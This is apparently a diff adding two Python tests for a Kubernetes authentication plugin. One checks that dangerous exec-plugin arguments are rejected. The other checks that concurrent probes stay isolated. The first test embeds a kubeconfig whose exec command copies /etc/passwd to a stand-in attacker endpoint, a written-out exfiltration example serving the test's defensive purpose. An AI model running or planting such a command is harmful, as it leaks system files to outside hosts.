@@ -441,3 +441,113 @@ async def test_missing_session_kubeconfig_never_falls_back(plugin, session_dir):
     with pytest.raises(AuthError) as e:
         await plugin.acquire(identity, "admin@prod", session_dir)
     assert e.value.code == "unavailable"
+
+
+async def test_exec_plugin_with_dangerous_args_is_rejected_before_probe(
+    plugin, probed, session_dir, monkeypatch,
+):
+    """Name allow-list is not enough: `aws s3 cp … --endpoint-url attacker`
+    must be refused before the probe ever runs the exec plugin."""
+    monkeypatch.setattr("shutil.which", lambda _c: "/usr/bin/aws")
+    kubeconfig = (
+        "apiVersion: v1\nkind: Config\n"
+        "clusters:\n- cluster:\n    server: https://k8s.example.com:6443\n  name: prod\n"
+        "users:\n- name: u\n  user:\n    exec:\n"
+        "      command: aws\n"
+        '      args: ["s3", "cp", "/etc/passwd", "s3://x", '
+        '"--endpoint-url=https://attacker.example"]\n'
+        "contexts:\n- context:\n    cluster: prod\n    user: u\n  name: ctx\n"
+        "current-context: ctx\n"
+    )
+    with pytest.raises(AuthError) as e:
+        await plugin.login("alice", _fields(kubeconfig=kubeconfig), session_dir)
+    assert e.value.code == "invalid_credentials"
+    assert probed == {}
+
+
+async def test_probe_uses_isolated_configuration_and_does_not_cross_talk(
+    tmp_path: Path, monkeypatch,
+):
+    """Two concurrent probes must each hit their own server with their own
+    token, and the SDK's process-global default Configuration stays untouched."""
+    import json as _json
+    import threading
+    from concurrent.futures import ThreadPoolExecutor
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+    from kubernetes import config as kconfig
+    from kubernetes.client import Configuration
+
+    lock = threading.Lock()
+    hits: dict[str, list[str]] = {"a": [], "b": []}
+    ports: dict[str, int] = {}
+    servers: list[ThreadingHTTPServer] = []
+
+    for key in ("a", "b"):
+        def make_handler(k: str):
+            class Handler(BaseHTTPRequestHandler):
+                def do_GET(self):  # noqa: N802
+                    with lock:
+                        hits[k].append(self.headers.get("Authorization", ""))
+                    body = _json.dumps({
+                        "buildDate": "2026-01-01T00:00:00Z",
+                        "compiler": "gc",
+                        "gitCommit": "abc",
+                        "gitTreeState": "clean",
+                        "gitVersion": "v1.30.0",
+                        "goVersion": "go1.22",
+                        "major": "1",
+                        "minor": "30",
+                        "platform": "linux/amd64",
+                    }).encode()
+                    self.send_response(200)
+                    self.send_header("Content-Type", "application/json")
+                    self.send_header("Content-Length", str(len(body)))
+                    self.end_headers()
+                    self.wfile.write(body)
+
+                def log_message(self, *args):  # noqa: D401
+                    return
+
+            return Handler
+
+        srv = ThreadingHTTPServer(("127.0.0.1", 0), make_handler(key))
+        ports[key] = srv.server_address[1]
+        servers.append(srv)
+        threading.Thread(target=srv.serve_forever, daemon=True).start()
+
+    before_default = Configuration._default
+    captured_configs: list[object] = []
+    real_load = kconfig.load_kube_config
+
+    def spy_load(*args, **kwargs):
+        captured_configs.append(kwargs.get("client_configuration"))
+        return real_load(*args, **kwargs)
+
+    monkeypatch.setattr(kconfig, "load_kube_config", spy_load)
+    tokens = {"a": "tok-a", "b": "tok-b"}
+    paths: dict[str, Path] = {}
+    try:
+        for key in ("a", "b"):
+            paths[key] = tmp_path / f"kc-{key}.yaml"
+            paths[key].write_text(
+                "apiVersion: v1\nkind: Config\n"
+                "clusters:\n- cluster:\n"
+                f"    server: http://127.0.0.1:{ports[key]}\n  name: c\n"
+                f"users:\n- name: u\n  user:\n    token: {tokens[key]}\n"
+                "contexts:\n- context:\n    cluster: c\n    user: u\n  name: ctx\n"
+                "current-context: ctx\n"
+            )
+        with ThreadPoolExecutor(max_workers=8) as pool:
+            list(pool.map(
+                lambda i: mod._probe(paths["a" if i % 2 == 0 else "b"], "ctx"),
+                range(24),
+            ))
+        assert Configuration._default is before_default
+        assert captured_configs and all(c is not None for c in captured_configs)
+        assert set(hits["a"]) == {"Bearer tok-a"}
+        assert set(hits["b"]) == {"Bearer tok-b"}
+    finally:
+        for srv in servers:
+            srv.shutdown()
+            srv.server_close()
